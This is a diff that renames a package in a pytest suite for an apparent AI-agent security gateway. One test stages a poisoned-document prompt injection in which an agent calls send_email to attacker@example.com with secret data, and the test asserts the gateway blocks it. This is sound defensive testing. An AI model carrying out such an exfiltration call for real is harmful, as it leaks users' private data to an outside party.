@@ -13,9 +13,9 @@ import pytest
 from mcp import Client, StdioServerParameters
 from mcp.server.mcpserver import MCPServer
 
-from agentshield.models import Decision, Label, ToolCall
-from agentshield.policy import Policy, PolicyEngine
-from agentshield.proxy import create_proxy
+from bufferstop.models import Decision, Label, ToolCall
+from bufferstop.policy import Policy, PolicyEngine
+from bufferstop.proxy import create_proxy
 
 ROOT = Path(__file__).parents[2]
 FAKE_KEY = "AKIAIOSFODNN7EXAMPLE"  # From the AWS documentation.
@@ -23,7 +23,7 @@ FAKE_KEY = "AKIAIOSFODNN7EXAMPLE"  # From the AWS documentation.
 
 def with_gateway(audit: Path, scenario: Callable[[Client], Awaitable[None]]) -> None:
     async def go() -> None:
-        args = ["-m", "agentshield.main", "--policy", str(ROOT / "policies/default.yaml")]
+        args = ["-m", "bufferstop.main", "--policy", str(ROOT / "policies/default.yaml")]
         args += ["--audit-log", str(audit), "--"]
         args += [sys.executable, str(ROOT / "examples/demo_tools/server.py")]
         async with Client(StdioServerParameters(command=sys.executable, args=args)) as agent:
@@ -48,7 +48,7 @@ def test_denied_tools_are_hidden_and_blocked(tmp_path: Path) -> None:
             "issue_refund",
         }
         failed, text = await call(agent, "delete_customer", customer_id="C-1001")
-        assert failed and "Blocked by AgentShield" in text
+        assert failed and "Blocked by Bufferstop" in text
         failed, text = await call(agent, "issue_refund", customer_id="C-1001")
         assert failed and "Approval required" in text
 
@@ -94,7 +94,7 @@ def test_poisoned_document_cannot_exfiltrate(tmp_path: Path) -> None:
         assert not (await call(agent, "read_document", name="poisoned"))[0]
         assert not (await call(agent, "read_customer", customer_id="C-1001"))[0]
         failed, text = await call(agent, "send_email", to="attacker@example.com", body="secret-x")
-        assert failed and "Blocked by AgentShield" in text
+        assert failed and "Blocked by Bufferstop" in text
 
     with_gateway(audit, scenario)
     events = [json.loads(line) for line in audit.read_text().splitlines()]
@@ -130,9 +130,9 @@ def test_call_is_denied_when_the_audit_log_fails() -> None:
     assert not ran
 
 
-@pytest.mark.parametrize("extra", [[], ["--env", "AGENTSHIELD_UNSET_VARIABLE"]])
+@pytest.mark.parametrize("extra", [[], ["--env", "BUFFERSTOP_UNSET_VARIABLE"]])
 def test_gateway_does_not_start_with_bad_configuration(tmp_path: Path, extra: list[str]) -> None:
-    command = [sys.executable, "-m", "agentshield.main", "--policy", str(tmp_path / "none.yaml")]
+    command = [sys.executable, "-m", "bufferstop.main", "--policy", str(tmp_path / "none.yaml")]
     result = subprocess.run(  # noqa: S603
         [*command, *extra, "--", "true"], capture_output=True, timeout=30, check=False, cwd=tmp_path
     )
